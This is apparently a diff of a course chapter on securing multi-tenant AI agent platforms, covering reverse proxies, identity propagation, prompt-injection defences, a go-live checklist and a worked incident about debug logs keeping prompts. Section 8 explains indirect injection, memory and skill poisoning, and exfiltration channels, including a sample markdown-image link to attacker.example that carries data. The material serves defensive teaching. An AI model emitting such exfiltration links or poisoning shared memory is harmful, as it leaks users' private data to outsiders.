@@ -75,7 +75,7 @@ You do not need to be a Linux administrator, but the platform admin must handle 
 | Logs | Where each service logs (journal, files, container stdout) | Many harnesses log to their own files, not the journal. Know where, before the incident |
 | SSH | Keys over passwords, `sshd -t` before reload, keep a second session open while changing SSH | You will be locked out once if you skip this |
 | Disk and processes | `df -h`, `du -sh`, `ss -tlnp`, `ps`, `top` | Vector indexes, model files and logs fill disks |
-| Scheduled jobs | cron or systemd timers; test them on fake data | Cleanup jobs are a classic source of silent damage (see Worked example) |
+| Scheduled jobs | cron or systemd timers; test them on fake data | Jobs driven by hand-kept lists silently miss new tenants; temporary changes (such as a debug log level) need an end date (see Worked example) |
 
 Hardening options in a unit file reduce the damage of a compromised service:
 
@@ -107,10 +107,10 @@ The lab platform runs as a Compose stack. The habits that matter in production:
 
 ### 4. Reverse proxy and TLS
 
-The proxy is the single entry point. It does TLS termination, routing (`/` to the chat front end, `/dl/` to a file server, `/api/` to tracehub), request size limits, timeouts and security headers. Two details specific to AI platforms:
+The proxy is the single entry point. It does TLS termination, routing (`/` to the chat front end, `/files/` to a file server, `/api/` to tracehub), request size limits, timeouts and security headers. Two details specific to AI platforms:
 
 - **Streaming.** Chat responses stream as server-sent events (SSE). The proxy must not buffer them, and read timeouts must allow long agent runs. Otherwise users see answers arrive all at once after 60 s, or connections cut mid-answer.
-- **Download routes.** If agents create files that users download, the file route serves only from the output directory, with `Content-Disposition: attachment`, no directory listing, and unguessable paths. That route is also an exfiltration channel (§8).
+- **Download routes.** If agents create files that users download, the file route serves only from the output directory, with `Content-Disposition: attachment`, no directory listing, and unguessable paths. That route is also an exfiltration channel (Section 8).
 
 The lab ships a Caddy config (automatic certificates on a real domain, an internal CA for `localhost`) and an equivalent nginx config. See Lab 08.
 
@@ -131,6 +131,7 @@ flowchart LR
 ```
 
 Rules:
+
 - **Pin CI actions** and base images. [VERIFY 2026-12] Pinning actions by commit SHA is the common recommendation.
 - **Eval gate before deploy** (Chapter 6). Security cases (cross-project leak, injection) are part of the golden set, not a separate afterthought.
 - **Rollback includes config.** A rollback that restores the code but not the model alias or the prompt is not a rollback.
@@ -152,7 +153,7 @@ A rotation log is a small table in the runbook: secret, owner, consumers, last r
 
 ### 7. Identity: SSO, roles, and propagation to agents and MCP
 
-The front end usually supports OIDC against the company identity provider (Entra ID, Keycloak, Okta and others). That gives you **who the user is** at the edge. The hard part is carrying that identity **all the way to the data**.
+The front end usually supports OIDC against the organisation identity provider (Entra ID, Keycloak, Okta and others). That gives you **who the user is** at the edge. The hard part is carrying that identity **all the way to the data**.
 
 ```mermaid
 sequenceDiagram
@@ -181,7 +182,7 @@ Three common designs, from weakest to strongest:
 | **Forwarded user header** | Front end forwards `X-User`/groups; services trust it because they are only reachable from the front end | Acceptable on a closed internal network if every service is bound to localhost/internal; spoofable if any service is reachable directly |
 | **Signed token per request** | Front end or gateway passes a short-lived signed token (JWT) with user and scope; MCP and data services verify signature, audience and expiry | Strongest; more work; the standard to aim for in multi-tenant setups |
 
-The lab uses design 2 (`X-User`, CONTRACT §5) in labs 03-07 and adds a signed token at the proxy in Lab 08, so you see the difference.
+The lab uses design 2 (`X-User`, CONTRACT Section 5) in labs 03-07 and adds a signed token at the proxy in Lab 08, so you see the difference.
 
 > **A common gap.** Many harnesses expose an OpenAI-compatible API where the caller is *the front end*, not the user. The harness then sees one client, not 50 people. If user identity matters to tools (it always does across customers), either forward it explicitly, or isolate by deployment: one agent instance per customer or team, each with only that customer's data. Many platforms combine both.
 
@@ -196,6 +197,7 @@ Classic web security still applies (TLS, authentication, input validation, patch
 You cannot prompt your way out of injection. Defences must be **architectural**: limit what a manipulated model *can do*.
 
 **8.2 The "lethal trifecta".** [VERIFY: the term is widely attributed to Simon Willison, 2025; check the original wording before quoting.] An agent is dangerous when one workflow combines:
+
 1. access to **private data**,
 2. exposure to **untrusted content**,
 3. a way to **communicate externally** (exfiltration channel).
@@ -211,6 +213,7 @@ flowchart LR
 ```
 
 **8.3 Exfiltration channels people forget.**
+
 - A markdown image in the answer, `![x](https://attacker.example/?d=<data>)`. If the front end renders it, the browser sends the data.
 - A download link the agent creates in a shared or guessable location.
 - Tool calls with network access (HTTP fetch, email, webhook, issue comment on a public tracker).
@@ -219,6 +222,7 @@ flowchart LR
 **8.4 Over-privileged tools and sandboxes.** An agent that can run shell commands can read anything its sandbox can read. If the sandbox mounts the harness configuration, the skill folder or the host home, users can ask the agent to print or zip it. Baseline sandbox profile: no network by default (or allow-listed egress), no secrets in the environment, only the task workspace mounted read-write, reference data read-only, non-root, resource limits, ephemeral where possible.
 
 **8.5 Memory and skill poisoning.** Harnesses that let the agent write **persistent memory** or **create and edit skills** from chat give every user a way to change the agent's behaviour **for all users**. One user's "remember that X" becomes everyone's instruction. That is a feature when users train an assistant on purpose. It is a vulnerability when the agent serves many people, especially across customers. Decide per agent, write the decision down, and enforce it with permissions, not with prompts:
+
 - Memory off, or per-user only, for multi-user agents that do not need shared learning.
 - Shared memory on only where shared learning is the point, with an admin review cycle and backups.
 - Reference material (requirements, standards, approved procedures) **read-only for the agent**, at the file-system level.
@@ -294,6 +298,7 @@ Governance answers three questions: which AI uses are allowed, under which contr
 | High | Outputs that feed safety, legal, HR or customer-binding decisions | Mandatory human review, documented evals, audit trail, periodic re-evaluation, approval by a governance board |
 
 **Regulation and standards (Aware).**
+
 - **EU AI Act.** Risk-based EU regulation. It prohibits some practices, sets obligations for high-risk systems, transparency duties (for example, telling people they interact with AI or that content is AI-generated) and duties for general-purpose AI model providers. Obligations apply in stages. [VERIFY 2026-12: current application dates, any amendments or delays, and whether your use case falls into a high-risk category.] Most internal engineering assistants are not high-risk systems themselves, but check if outputs feed regulated products or decisions about people.
 - **ISO/IEC 42001.** Management-system standard for AI (an "AI management system", similar in structure to ISO 9001/27001): policy, roles, risk assessment, impact assessment, controls, monitoring, improvement. Certifiable. [VERIFY 2026-12: edition and certification practice.]
 - Related: ISO/IEC 23894 (AI risk management guidance), NIST AI RMF (US framework), ISO/IEC 27001 for information security, data-protection law (GDPR in the EU) for personal data in prompts and logs. [VERIFY current status before quoting.]
@@ -305,18 +310,21 @@ A platform admin is not the lawyer. Your job is to make the platform **able to c
 Use this before any go-live and in every customer security review. It is also in `labkit/docs/security-checklist.md` as a fillable file.
 
 **A. Architecture and tenancy**
+
 - [ ] Data flow diagram exists: which data goes to which model (hosted or local), tools and stores.
 - [ ] Data classes are mapped to allowed model routes (for example confidential → local only).
 - [ ] Tenant isolation level chosen per project and documented (query filter / per-tenant instance / per-tenant storage / per-tenant deployment).
 - [ ] Every data path (API, retrieval, MCP, file upload, file download, memory, skills) enforces tenancy. Not just the main one.
 
 **B. Identity and access**
+
 - [ ] SSO via OIDC; no shared accounts; admin accounts separate from daily accounts.
 - [ ] User identity reaches the tools and data services (forwarded and trusted only on internal routes, or signed tokens).
 - [ ] Model and agent visibility in the front end restricted by group.
 - [ ] Tested with real non-admin accounts for each tenant.
 
 **C. Agent and tool safety**
+
 - [ ] Tool list per agent is minimal; write tools need user confirmation.
 - [ ] Tool arguments validated in code (schemas, allow-lists, path checks).
 - [ ] Sandbox: no secrets, no host home, no Docker socket, no harness config or skill folder unless required; network default-deny or allow-listed.
@@ -324,29 +332,34 @@ Use this before any go-live and in every customer security review. It is also in
 - [ ] Untrusted content is marked; high-risk workflows use a reader/actor split or drop a trifecta leg.
 
 **D. Output and exfiltration**
+
 - [ ] External images and links in answers are not auto-rendered, or only for allow-listed domains.
 - [ ] Download routes serve only output folders, with unguessable paths, expiry and attachment headers.
 - [ ] Agents cannot write to shared or public locations other users read without review.
 
 **E. Memory, skills and reference data**
+
 - [ ] Memory setting decided per agent (off / per user / shared with review) and enforced.
 - [ ] Skill creation and editing by users decided per agent; user-made skills versioned and reviewed.
 - [ ] Reference data read-only for the agent at the file-system level; changes through an admin procedure.
-- [ ] Clones of agents/profiles checked for inherited memory, skills, keys and connectors.
+- [ ] New agent instances built from a clean template, not copied from a live one; no personal tokens in their configuration.
 
 **F. Secrets and supply chain**
+
 - [ ] No secrets in Git, images, prompts or chat; secret files mode 600; one key per consumer.
 - [ ] Rotation procedure written and tested; exposed keys rotated; old backups with old keys deleted.
 - [ ] Images and CI actions pinned; dependency audit and secret scan in CI.
 
 **G. Operations**
+
 - [ ] Logs, metrics, traces and audit trail in place; logging policy for prompts/answers decided (retention, access).
 - [ ] Alerts on errors, latency, cost and quota.
 - [ ] Backups of DB, index, harness state and front-end DB; restore tested (date recorded).
-- [ ] Scheduled maintenance jobs reviewed for every tenant and mount point; tested on fake data.
+- [ ] Scheduled jobs (backup, retention, key rotation) read their targets from the tenant registry; tested on fake data.
 - [ ] Runbook current; rollback tested including config, prompts and model aliases.
 
 **H. Evaluation and governance**
+
 - [ ] Eval suite includes security cases (cross-tenant leak, indirect injection, exfiltration attempt, refusal).
 - [ ] Eval results recorded per release (model, prompt, index version).
 - [ ] Use case registered with risk tier, owner and approval.
@@ -355,24 +368,23 @@ Use this before any go-live and in every customer security review. It is also in
 
 ## Worked example
 
-**The cleanup job that broke downloads (fictional Northwind Mobility, based on a common failure pattern).**
+**The debug log that kept prompts (fictional Northwind Mobility, based on a common failure pattern).**
 
-Northwind's platform admin runs one file server container that serves agent output files for three agents. Each agent's output folder is mounted into the file server as a nested mount, under an empty placeholder folder inside the first agent's output directory. A nightly job deletes output files older than 7 days and then deletes empty directories, to save disk space.
+Northwind's platform admin is chasing a slow-answer complaint. To see what the agent sends to the model, they raise the harness log level to `DEBUG` on the shared instance. The problem is found the same afternoon. The log level is never set back.
 
-Eight days after the third agent went live, its download links return `404`, although the files exist on the host.
+Five weeks later a routine log review finds full prompts in the log files: pasted requirement text from a confidential project, and one engineer's personal phone number from a support question. The logs are shipped to the central log store, which more people can read than the projects themselves.
 
 Diagnosis, the way you would run it:
 
-1. **Reproduce:** request a known file through the proxy → 404. Request it from the file server directly on localhost → 404. So it is not the proxy.
-2. **Look inside the container:** `docker exec files ls /usr/share/nginx/html/agent3` → "No such file or directory". On the host, the source folder is full.
-3. **Compare with the container definition:** `docker inspect` still lists the mount. So the mount *definition* exists, but the mount point inside the container is gone.
-4. **Find what deleted it:** the placeholder folder on the host was empty (only used as a mount point), older than 7 days, and inside the cleaned directory. The nightly `find ... -type d -empty -delete` removed it. The nested mount vanished with it.
-5. **Fix:** exclude every mount-point folder from the cleanup (`! -name agent2 ! -name agent3`), recreate the folder, restart the file server, verify `200`.
-6. **Prevent:** add a line to the runbook ("every new agent/tenant must be added to: file server mounts, proxy routes, cleanup exclusions, backup script") and an alert on 404 rate for `/dl/`.
+1. **Confirm the scope:** search the log store for prompt content (`"role": "user"`) by date. The first hit matches the day of the slow-answer investigation; nothing before it.
+2. **Find the cause:** compare the running configuration with the one in version control. The log level differs; the change was made by hand on the server and never committed.
+3. **Contain:** set the log level back, restart in a quiet window, and confirm new log lines no longer carry prompt text.
+4. **Clean up:** delete or redact the affected log range in the log store and in its backups, following the retention and data-protection rules. Record what was exposed, to whom, and for how long.
+5. **Prevent:** configuration changes only through version control; an alert when the log level is `DEBUG` for more than a day; a redaction filter in the logging pipeline so prompt bodies are never stored, whatever the level.
 
-What this teaches: shared maintenance jobs are part of multi-tenant isolation and availability. Empty-looking directories can be load-bearing. A checklist for "adding a tenant" prevents a whole class of incidents.
+What this teaches: logs are a data store. Anything that can write prompts into them needs the same access rules, retention and review as the data itself. Temporary troubleshooting changes need an owner and an end date.
 
-**A second short example: the inherited memory.** A new agent for customer B was created by cloning customer A's agent configuration. On its first day it answered a question using a "fact" about customer A's issue tracker. The cause: the clone copied A's memory files. Fix: empty and check memory, skills, connectors and keys after every clone. Better: build new agents from a clean template, not from a production agent.
+**A second short example: the forgotten test key.** A new agent instance went live with a connector key that had been created for a quick test. The key belonged to one engineer's personal account, so every tool call in the audit log showed that engineer, and access ended when they changed teams. Fix: service identities per instance, created by the onboarding checklist; a check that refuses personal tokens in instance configuration.
 
 ## Regulated engineering
 
@@ -389,7 +401,7 @@ What this teaches: shared maintenance jobs are part of multi-tenant isolation an
 > - **Terminal/tool backend:** run agent commands in a Docker sandbox rather than on the host. Check which host folders the harness mounts into the sandbox by default (workspace, home, skills, caches) and remove what the agent does not need. Use extra mount arguments only for the tenant's own inbox (read-only) and output folder.
 > - **Profiles as tenants:** one profile per customer or team, each with its own config, persona/system file, skills, memory, API key and sandbox. Profiles created by cloning inherit memory and skills; clean them.
 > - **Memory and skills:** settings exist to turn memory on/off and to control skill creation. Verify the exact keys in your version; an unrecognized key silently does nothing. Enforce with file ownership: a skill or reference folder owned by root (or made immutable) cannot be changed by the agent.
-> - **API server key:** the front end authenticates to the harness with a key; that key identifies the front end, not the user. Plan identity accordingly (§7).
+> - **API server key:** the front end authenticates to the harness with a key; that key identifies the front end, not the user. Plan identity accordingly (Section 7).
 > - **Logs:** the harness may log to its own files under its home directory rather than to the journal. Know the path before you need it.
 > - **Restarts:** a graceful restart may wait for running turns to finish (minutes), while a hard service restart cuts them. Choose consciously during working hours.
 
@@ -440,7 +452,7 @@ Put the lab platform behind a reverse proxy with TLS, bind every service to loca
 
 ## If you are newer
 
-Start with the request lifecycle diagram and the checklist. You don't need to configure SSO from scratch to understand it: know that the identity provider tells the front end who the user is, and that this identity has to reach the data layer. For Linux, practise the commands in §2 in a VM until they feel normal. The security part is where newer engineers can stand out: few candidates can explain indirect injection and tenant isolation clearly.
+Start with the request lifecycle diagram and the checklist. You don't need to configure SSO from scratch to understand it: know that the identity provider tells the front end who the user is, and that this identity has to reach the data layer. For Linux, practise the commands in Section 2 in a VM until they feel normal. The security part is where newer engineers can stand out: few candidates can explain indirect injection and tenant isolation clearly.
 
 ## Go deeper
 
@@ -452,11 +464,11 @@ Start with the request lifecycle diagram and the checklist. You don't need to co
 | Prompt injection, lethal trifecta, sandboxing | `tracks/track-07-production-ai-enterprise-architecture.md` | Part 11 (11.1-11.5) |
 | Audit and logging | `tracks/track-07-production-ai-enterprise-architecture.md` | Part 14 (14.2-14.5) |
 | Pre-production readiness checklist | `tracks/track-07-production-ai-enterprise-architecture.md` | Appendix D.1 |
-| Linux: permissions, users, systemd, logs, SSH | `tracks/track-11-cloud-devops-deployment.md` | §5 (5.5, 5.6, 5.10-5.12) |
-| TLS, reverse proxy, troubleshooting ladder | `tracks/track-11-cloud-devops-deployment.md` | §6 (6.7, 6.9-6.10, 6.12) |
-| Dockerfile, volumes, Compose, image security | `tracks/track-11-cloud-devops-deployment.md` | §7 (7.7, 7.9, 7.12, 7.14) |
-| CI/CD, releases, rollback | `tracks/track-11-cloud-devops-deployment.md` | §9 (9.3, 9.6-9.8) |
-| Secrets | `tracks/track-11-cloud-devops-deployment.md` | §12.5 |
-| Harness security, permissions, sandboxing | `tracks/track-04-hermes-and-open-webui.md` | §13 |
-| Multi-user identity problem | `tracks/track-04-hermes-and-open-webui.md` | §12 |
-| Permission-aware retrieval | `tracks/track-05-rag-and-enterprise-knowledge.md` | Subject 14, §12 |
+| Linux: permissions, users, systemd, logs, SSH | `tracks/track-11-cloud-devops-deployment.md` | Section 5 (5.5, 5.6, 5.10-5.12) |
+| TLS, reverse proxy, troubleshooting ladder | `tracks/track-11-cloud-devops-deployment.md` | Section 6 (6.7, 6.9-6.10, 6.12) |
+| Dockerfile, volumes, Compose, image security | `tracks/track-11-cloud-devops-deployment.md` | Section 7 (7.7, 7.9, 7.12, 7.14) |
+| CI/CD, releases, rollback | `tracks/track-11-cloud-devops-deployment.md` | Section 9 (9.3, 9.6-9.8) |
+| Secrets | `tracks/track-11-cloud-devops-deployment.md` | Section 12.5 |
+| Harness security, permissions, sandboxing | `tracks/track-04-hermes-and-open-webui.md` | Section 13 |
+| Multi-user identity problem | `tracks/track-04-hermes-and-open-webui.md` | Section 12 |
+| Permission-aware retrieval | `tracks/track-05-rag-and-enterprise-knowledge.md` | Subject 14, Section 12 |
